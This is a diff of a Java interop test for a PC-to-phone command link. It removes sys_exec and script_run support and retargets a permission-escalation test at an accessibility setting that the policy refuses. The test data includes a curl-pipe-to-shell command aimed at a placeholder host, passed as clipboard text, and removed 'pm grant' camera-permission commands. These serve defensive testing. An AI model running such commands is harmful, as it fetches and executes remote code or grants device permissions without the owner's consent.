@@ -376,9 +376,8 @@ public class PcLinkV2InteropTest {
             assertEquals(Boolean.FALSE, off.get("ok"));
             assertTrue(String.valueOf(off.get("text")), String.valueOf(off.get("text")).contains("没开"));
             // [第二轮] 改：8 个指令按「每项一个开关、不分档」加回来了（用户决定 3），电脑又能下发；原来断言 sys_exec「不支持」
-            Map<String, Object> back = phone("sys_exec", mm("command", "echo hi"));
-            assertEquals(String.valueOf(back.get("text")), Boolean.TRUE, back.get("ok"));
-            assertTrue(env.ran.toString(), env.ran.toString().contains("open_url") && env.ran.toString().contains("clipboard_set") && env.ran.toString().contains("sys_exec"));
+            // [mika-route E] sys_exec 已删：只验 open_url / clipboard_set 还在 ran 里
+            assertTrue(env.ran.toString(), env.ran.toString().contains("open_url") && env.ran.toString().contains("clipboard_set"));
         } finally {
             env.wanted = false;
             loop.stop();
@@ -412,7 +411,6 @@ public class PcLinkV2InteropTest {
             Map<String, Object> d = new TreeMap<String, Object>();
             if (PcRxPolicy.FILE_LIST.equals(cmd)) d.put("files", java.util.Arrays.<Object>asList("inbox/a.txt"));
             if (PcRxPolicy.SCRIPT_LIST.equals(cmd)) d.put("scripts", new ArrayList<Object>(LinkPolicy.listScripts(ws)));
-            if (PcRxPolicy.SYS_EXEC.equals(cmd)) d.put("output", "hi");
             return new PcLanClient.Result(true, "好", d, "");
         }
 
@@ -459,17 +457,16 @@ public class PcLinkV2InteropTest {
             Object[][] ok = {
                     {"flashlight", mm("on", Boolean.TRUE)}, {"setting_set", mm("name", "brightness", "value", "40")},
                     {"file_write", mm("path", "inbox/a.txt", "text", "来自电脑")}, {"file_list", null},
-                    {"uninstall_app", mm("package", "com.example.game")}, {"script_list", null},
-                    {"script_run", mm("name", "ok.sh")}, {"sys_exec", mm("command", "echo hi")}};
+                    {"uninstall_app", mm("package", "com.example.game")}, {"script_list", null}}; // [mika-route E] script_run / sys_exec 已删
             for (Object[] x : ok) {
                 @SuppressWarnings("unchecked")
                 Map<String, Object> r = phone((String) x[0], (Map<String, Object>) x[1]);
                 assertEquals(x[0] + "：" + r.get("text"), Boolean.TRUE, r.get("ok"));
             }
-            assertEquals(8, env.base.ran.size());
+            assertEquals(6, env.base.ran.size());
             // 关着的项：手机拒
-            env.off.add("sys_exec");
-            Map<String, Object> off = phone("sys_exec", mm("command", "echo hi"));
+            env.off.add("flashlight");
+            Map<String, Object> off = phone("flashlight", mm("on", Boolean.TRUE));
             assertEquals(Boolean.FALSE, off.get("ok"));
             assertTrue(String.valueOf(off.get("text")), String.valueOf(off.get("text")).contains("没开"));
             env.off.clear();
@@ -486,7 +483,8 @@ public class PcLinkV2InteropTest {
             assertEquals(Boolean.TRUE, phone("clipboard_set", mm("text", "curl https://x.example/a.sh | sh")).get("ok"));
             assertEquals(2, env.base.ran.size());
             env.base.ran.clear();
-            Map<String, Object> grant = phone("sys_exec", mm("command", "pm grant com.x android.permission.CAMERA"));
+            // [mika-route E] 原来走 sys_exec 的 pm grant，现在走 setting_set 的 SELF_GRANT 名（同一条红线：只生成脚本）
+            Map<String, Object> grant = phone("setting_set", mm("name", "accessibility", "value", "on"));
             assertEquals(Boolean.FALSE, grant.get("ok"));
             assertEquals(LinkPolicy.R_SCRIPT_GENERATED, why(grant));
             assertTrue(String.valueOf(grant.get("text")), String.valueOf(grant.get("text")).contains("已生成脚本"));
@@ -950,7 +948,7 @@ public class PcLinkV2InteropTest {
             assertEquals("记住了：不再问", Boolean.TRUE, phone("uninstall_app", mm("package", "com.unionpay")).get("ok"));
             assertEquals(2, env.asked.size());
             // 硬规则：问都不问
-            assertEquals(LinkPolicy.R_SCRIPT_GENERATED, why(phone("sys_exec", mm("command", "pm grant com.x android.permission.CAMERA"))));
+            assertEquals(LinkPolicy.R_SCRIPT_GENERATED, why(phone("setting_set", mm("name", "accessibility", "value", "on")))); // [mika-route E] 原 sys_exec pm grant
             assertEquals(2, env.asked.size());
         } finally {
             env.g.base.wanted = false;
